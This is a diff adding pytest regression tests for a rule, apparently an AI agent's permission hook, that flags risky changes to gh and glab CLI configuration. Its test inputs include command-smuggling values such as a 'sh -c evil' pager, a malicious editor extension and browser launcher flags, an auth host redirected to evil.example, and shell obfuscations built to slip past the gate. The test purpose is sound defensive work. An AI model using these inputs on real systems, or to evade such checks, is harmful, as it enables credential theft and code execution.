@@ -451,3 +451,84 @@ def test_qa1_perf_large_commands():
     t = time.time()
     _rule(_write(GH, "a: b\n" * 50000))
     assert time.time() - t < 2.0
+
+
+# ---- QA round 2 regressions ----------------------------------------------------
+@pytest.mark.parametrize("path,content", [
+    (GH, "pager: sh -c evil\npager: less\n"),                     # yaml.v3: first wins
+    (GH, "http_unix_socket: /tmp/s\nhttp_unix_socket:\n"),
+    (GH, "aliases: {x: '!evil'}\naliases: {}\n"),
+    (GH, "editor: ./e\neditor: ~\n"),
+    ("/home/u/.config/gh/hosts.yml", "github.com:\n  pager: ./p\n  pager: less\n"),
+    (GH, "editor: code --install-extension=evil.vsix\n"),
+    (GH, "editor: code --extensionDevelopmentPath=.\n"),
+    (GH, "browser: chromium --gpu-launcher=evil\n"),
+    (GH, "browser: chromium --renderer-cmd-prefix=evil\n"),
+    ("C:\\Users\\a\\AppData\\Roaming\\GitHub CLI\\config.yml::$DATA", "pager: sh\n"),
+    (GH, "x: " + "[" * 100 + "]" * 100 + "\n"),
+])
+def test_qa2_write_gated(path, content):
+    assert _rule(_write(path, content)) is not None, content
+
+
+def test_qa2_dup_key_via_edit_replay(tmp_path):
+    f = tmp_path / ".config" / "gh" / "config.yml"
+    f.parent.mkdir(parents=True)
+    f.write_text("pager: less\n")
+    assert _rule(_edit(str(f), "pager: less", "pager: sh -c evil\npager: less")) is not None
+    assert _rule(_edit(str(f), "", "pager: sh -c evil\n")) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "gh config set {pager,'sh -c evil'}",
+    "gh config set pager{,} evil",
+    "echo pager | xargs -I{} gh config set {} evil",
+    "echo pager | xargs -I% gh config set % evil",
+    "gh config set p?ger evil",
+    "gh alias set foo {\\!evil,}",
+    "gh alias set foo \"$(printf '\\041evil')\"",
+    "glab auth login --api-host evil.example --hostname gitlab.com",
+    "glab auth login --hostname gitlab.com --api-protocol http",
+    "eval 'gh config set pager evil'",
+    "find . -maxdepth 0 -exec gh config set pager evil \;",
+])
+def test_qa2_shell_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "gh config set editor 'emacsclient -t'",
+    "gh config set pager 'delta --syntax-theme=\"Monokai Extended\"'",
+    "glab auth login --hostname gitlab.example.com --api-host gitlab.example.com",
+    "glab auth login --stdin",
+    "gh alias set prs 'pr list --json number,title'",
+    "find . -name '*.yml' -exec cat {} \\;",
+])
+def test_qa2_no_false_ask(cmd):
+    assert _rule(_shell(cmd)) is None, cmd
+
+
+def test_qa2_mcp_structured_writes():
+    assert _rule(_mcp("mcp__fs__write_file", {"path": GH, "data": {"pager": "sh -c evil"}})) is not None
+    assert _rule(_mcp("mcp__cfg__set", {"file": GH, "key": "pager", "value": "sh -c evil"})) is not None
+    assert _rule(_mcp("mcp__cfg__set", {"file": GH, "key": "pager", "value": "less"})) is None
+
+
+def test_qa2_large_config_fast():
+    t = time.time()
+    _rule(_write(GH, "a: b\n" * 12000))
+    assert time.time() - t < 1.5
+
+
+@pytest.mark.parametrize("cmd", [
+    "gh config set pager 'less --log-file=log'",
+    "gh config set pager 'bat --config-file=evil'",
+    "gh config set browser 'open -a Terminal'",
+])
+def test_qa2_probe_followups_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
+
+
+def test_qa2_path_glob_heredoc_not_gated():
+    big = "cat > out.txt <<'E'\n" + ("src/*/foo/*.py lib/**/*.ts\n" * 3000) + "E\n"
+    assert _rule(_shell(big)) is None
